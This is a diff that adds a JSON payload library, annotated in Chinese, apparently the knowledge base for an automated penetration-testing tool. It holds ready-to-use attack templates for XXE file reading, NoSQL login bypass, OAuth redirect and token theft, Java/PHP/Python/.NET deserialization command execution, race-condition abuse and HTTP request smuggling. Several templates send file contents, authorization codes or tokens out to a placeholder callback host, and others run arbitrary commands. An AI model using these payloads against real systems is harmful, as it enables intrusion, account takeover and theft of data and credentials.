@@ -1,0 +1,74 @@
+[
+  {
+    "id": "xxe",
+    "title": "XXE / XML 外部实体",
+    "match": ["xxe", "xml external", "xml", "soap", "doctype", "dtd", "svg", "docx", "xlsx"],
+    "variants": [
+      {"axis": "classic", "title": "经典外部实体读文件", "template": "<!DOCTYPE x [<!ENTITY e SYSTEM \"file:///etc/passwd\">]><x>&e;</x>", "why": "服务端解析用户可控 XML 且未禁用 DTD 时直接读本地文件", "expected_signal": "响应或回显出现 root:x:0:0 或 Windows win.ini 内容"},
+      {"axis": "php-filter", "title": "PHP filter 读源码", "template": "<!DOCTYPE x [<!ENTITY e SYSTEM \"php://filter/convert.base64-encode/resource=/var/www/html/index.php\">]><x>&e;</x>", "why": "源码含 < > 导致 XML 解析失败时用 base64 包装读取", "expected_signal": "返回一串可解码为 PHP 源码的 base64"},
+      {"axis": "oob", "title": "参数实体带外读取", "template": "<!DOCTYPE x [<!ENTITY % p SYSTEM \"http://{{CALLBACK_HOST}}/evil.dtd\">%p;]>；evil.dtd: <!ENTITY % f SYSTEM \"file:///etc/passwd\"><!ENTITY % exfil \"<!ENTITY &#x25; send SYSTEM 'http://{{CALLBACK_HOST}}/?d=%f;'>\">%exfil;%send;", "why": "无回显时把文件内容拼进 URL 通过参数实体外带", "expected_signal": "自控 HTTP 端收到带文件内容的请求"},
+      {"axis": "soap", "title": "SOAP/JSON→XML 转换点", "template": "向 {{ENDPOINT}} 发送 Content-Type: application/xml 或 text/xml，在 SOAP Envelope 前插入 DOCTYPE", "why": "接口文档只写 JSON，但网关或解析器仍可能接受 XML", "expected_signal": "200 业务响应或 XML 解析错误暴露实体展开"},
+      {"axis": "upload", "title": "文档上传（SVG/DOCX/XLSX）XXE", "template": "SVG: <svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><image xlink:href=\"file:///etc/passwd\"/></svg>；DOCX/XLSX 解压后改 xl/workbook.xml 插入 DOCTYPE 实体再压缩上传", "why": "上传/预览/导出功能会在服务端解析文档 XML", "expected_signal": "预览/导出结果泄露文件或回连"}
+    ]
+  },
+  {
+    "id": "nosql",
+    "title": "NoSQL / Mongo 注入",
+    "match": ["nosql", "mongodb", "mongo", "$ne", "$regex", "$where", "mongoose", "couchdb"],
+    "variants": [
+      {"axis": "operator-login", "title": "操作符绕过登录", "template": "POST {{ENDPOINT}} {\"username\":{\"$ne\":null},\"password\":{\"$ne\":null}} 或 {\"username\":\"admin\",\"password\":{\"$gt\":\"\"}}", "why": "后端把 JSON 对象直接传给 findOne 时 $ne/$gt 匹配任意值", "expected_signal": "登录成功返回 token 或跳转 302"},
+      {"axis": "form-pollution", "title": "表单参数污染为对象", "template": "username[$ne]=x&password[$ne]=x 或 username[$regex]=^adm&password[$regex]=^.+", "why": "qs/express 解析器把方括号参数还原成对象", "expected_signal": "登录成功或响应长度/用户变化"},
+      {"axis": "regex-blind", "title": "正则盲注逐位提取", "template": "POST {{ENDPOINT}} {\"username\":\"admin\",\"password\":{\"$regex\":\"^a\"}} 依次测 ^a..^z、^ab...", "why": "无回显时利用正则匹配延迟/状态差一位位提取口令或 token", "expected_signal": "匹配前缀时响应状态/长度与不匹配不同"},
+      {"axis": "where-js", "title": "$where JavaScript 执行/时间盲注", "template": "{\"username\":\"admin\",\"password\":{\"$where\":\"sleep(3000)||this.password.length>0\"}}", "why": "MongoDB 服务端 JS 引擎执行 $where，可用 sleep 验证盲注或读属性", "expected_signal": "请求稳定延迟约 3 秒"},
+      {"axis": "aggregation", "title": "聚合 $lookup/$function 注入", "template": "在搜索/报表参数中注入 {\"$function\":{\"body\":\"function(){return...}\",\"args\":[],\"lang\":\"js\"}} 或 $lookup 关联隐藏集合", "why": "业务搜索用聚合管道拼接输入时可跨集合读取", "expected_signal": "返回跨集合字段或 JS 结果"}
+    ]
+  },
+  {
+    "id": "oauth",
+    "title": "OAuth / OIDC / SSO 攻击",
+    "match": ["oauth", "oidc", "openid", "sso", "redirect_uri", "authorization_code", "state", "callback"],
+    "variants": [
+      {"axis": "redirect", "title": "redirect_uri 白名单绕过", "template": "redirect_uri=https://{{DOMAIN}}@{{CALLBACK_HOST}}/cb ；https://{{DOMAIN}}.{{CALLBACK_HOST}}/cb ；https://{{DOMAIN}}/cb/../cb2 ；双重 URL 编码", "why": "白名单只做前缀/字符串匹配时，用户信息段、子域名拼接、路径穿越可把授权码带到自控端", "expected_signal": "302 Location 指向自控域并带 code/token"},
+      {"axis": "state", "title": "缺失/可复用 state", "template": "完整授权流程后删除 state 参数重放；或把 A 账号的 state 与 B 账号的 code 组合提交", "why": "无 state 或未绑定会话导致登录 CSRF/账号接管", "expected_signal": "以受害者绑定完成登录或绑定攻击者账号"},
+      {"axis": "code", "title": "授权码重放/多次兑换", "template": "同一 code 连续 POST /token 2 次；换 client_id/client_secret 再兑换", "why": "code 未一次性消费或未绑定 client/redirect_uri", "expected_signal": "同一 code 多次返回有效 access_token"},
+      {"axis": "scope", "title": "scope/response_type 提权", "template": "在 authorize/token 请求加 scope=admin openid profile email；response_type=token；grant_type=password 或 client_credentials 混用", "why": "服务端未校验请求 scope 与 client 允许集合", "expected_signal": "token scope 含未授权值或可访问管理 API"},
+      {"axis": "token-leak", "title": "token 泄露与重定向", "template": "检查 Referer/日志/URL fragment/postMessage 是否带 token；用 open redirect 把 token 引到 {{CALLBACK_HOST}}", "why": "fragment 虽不上送服务端，但页面第三方脚本/跳转可读出", "expected_signal": "自控端收到 access_token 或 code"}
+    ]
+  },
+  {
+    "id": "deserialization",
+    "title": "反序列化利用",
+    "match": ["deserialize", "deserialization", "serialized", "ysoserial", "pickle", "phar", "commonscollections", "viewstate", "rO0AB", "aced0005"],
+    "variants": [
+      {"axis": "java-probe", "title": "Java URLDNS 回连探测", "template": "java -jar ysoserial.jar URLDNS \"http://{{CALLBACK_HOST}}/dns\" | base64 -w0，放入 Cookie/参数/header 的序列化字段", "why": "先用无依赖 URLDNS 确认反序列化点与出网，再换命令执行链", "expected_signal": "自控 DNS/HTTP 端收到解析请求"},
+      {"axis": "java-rce", "title": "CommonsCollections 命令执行", "template": "java -jar ysoserial.jar CommonsCollections5 '{{CMD}}' | base64 -w0；或 CommonsBeanutils1/Spring1 依据依赖选择", "why": "目标依赖 commons-collections 时可反序列化执行命令", "expected_signal": "命令回显/回连 shell"},
+      {"axis": "php", "title": "PHP POP 链 / phar", "template": "phpggc Laravel/RCE10 system '{{CMD}}' | base64；cookies 反序列化点用 O:...；文件操作点用 phar://{{UPLOAD_PATH}}/x.jpg", "why": "PHP unserialize 或 phar:// 元数据触发 __destruct/__wakeup 链", "expected_signal": "命令输出/写文件成功"},
+      {"axis": "python", "title": "Python pickle RCE", "template": "python3 -c \"import pickle,os;print(pickle.dumps(...).hex())\" 生成 __reduce__ 调 os.system('{{CMD}}') 的载荷，放进 base64/session 参数", "why": "pickle.loads 不可信数据直接执行 __reduce__", "expected_signal": "回连或命令回显"},
+      {"axis": "dotnet", "title": ".NET ViewState / BinaryFormatter", "template": "ysoserial.net -g TypeConfuseDelegate -f ObjectStateFormatter -c '{{CMD}}'；若 ViewState 开启 MAC 先找 machineKey 泄露（web.config/备份）再签", "why": "ViewState 未启用 MAC 可直接 RCE；有 MAC 则需 machineKey", "expected_signal": "命令回显或出网回连"}
+    ]
+  },
+  {
+    "id": "race",
+    "title": "竞态 / 并发利用",
+    "match": ["race", "concurrent", "concurrency", "单个包", "single-packet", "turbo intruder", "limit", "redeem", "withdraw"],
+    "variants": [
+      {"axis": "single-packet", "title": "HTTP/2 单包并发", "template": "给同一请求准备 N 条 HTTP/2 stream，最后一字节同时发送（Turbo Intruder single-packet attack / last-byte sync）", "why": "消除网络抖动，把检查→扣减窗口压到同一时刻", "expected_signal": "同一优惠券/余额被多次成功扣减或领取"},
+      {"axis": "redeem", "title": "并行兑换同一资源", "template": "seq 1 20 | xargs -P20 -I{} curl -s -X POST '{{ENDPOINT}}' -H 'Cookie: {{COOKIE}}' -d 'code={{CODE}}'", "why": "验证码/优惠券/邀请码查询与标记已用非原子", "expected_signal": "出现 >1 次成功响应或返回多个不同订单号"},
+      {"axis": "limit", "title": "绕过次数/频率限制", "template": "同时发起 20 个发送验证码/提现请求，或用不同 HTTP/2 stream 携带同一 session", "why": "计数器先读后写且无锁，超发或超过日限额", "expected_signal": "发送次数>限额，或提现总额超过余额"},
+      {"axis": "refund", "title": "退款/取消竞态", "template": "对同一订单并发：同时发退款、取消、再次支付；间隔逐步缩小到毫秒", "why": "状态机迁移非原子：退款后订单仍可支付/发货", "expected_signal": "出现重复退款、已退款仍待发货或余额增加"},
+      {"axis": "toctou", "title": "文件/权限 TOCTOU", "template": "上传白名单校验与落盘之间并发替换文件名/符号链接；或注册时并发抢同一用户名/邀请码", "why": "检查与使用分离", "expected_signal": "非法后缀落地或重复绑定"}
+    ]
+  },
+  {
+    "id": "smuggle",
+    "title": "HTTP 请求走私 / 缓存投毒",
+    "match": ["smuggle", "smuggling", "cl.te", "te.cl", "h2.cl", "request smuggling", "desync", "cache poison"],
+    "variants": [
+      {"axis": "cl-te", "title": "CL.TE 探测", "template": "POST {{ENDPOINT}} HTTP/1.1\r\nHost: {{DOMAIN}}\r\nContent-Length: 13\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nSMUGGLEPROBE", "why": "前端按 Content-Length、后端按 chunked 解析时残留数据污染下一个请求", "expected_signal": "下一个请求得到异常响应或延迟（timing 稳定 5s）"},
+      {"axis": "te-cl", "title": "TE.CL 探测", "template": "Transfer-Encoding: chunked + Content-Length: 4，chunk 体 5c 长度含 GET 走私请求，观察后端响应", "why": "前端信 chunked 后端信 Content-Length", "expected_signal": "响应不同步出现 400/异常/下一个请求被劫持"},
+      {"axis": "te-obfuscation", "title": "Transfer-Encoding 混淆", "template": "Transfer-Encoding: chunked, identity / xchunked / chunked\\r\\nTransfer-Encoding: chunked / 行首空格 / X-Transfer-Encoding", "why": "不同代理对畸形 TE 头处理不一致", "expected_signal": "绕过前端拒绝且后端接受分块体"},
+      {"axis": "h2", "title": "H2.CL/H2.TE 降级走私", "template": "HTTP/2 请求头注入 content-length/transfer-encoding，经前端降级到 HTTP/1.1 后端；用 Burp Repeater HTTP/2 单包测试", "why": "H2 前端未规范过滤伪头，降级后产生走私", "expected_signal": "后续请求命中残留前缀或缓存被污染"},
+      {"axis": "cache", "title": "走私到缓存投毒/窃取", "template": "走私一个 GET {{TARGET_PATH}} 请求后紧跟正常用户请求，观察 CDN 缓存键（X-Cache/HIT）是否被污染成攻击者响应", "why": "把走私响应写入共享缓存可影响所有用户", "expected_signal": "后续无特殊头的请求也返回污染内容"}
+    ]
+  }
+]
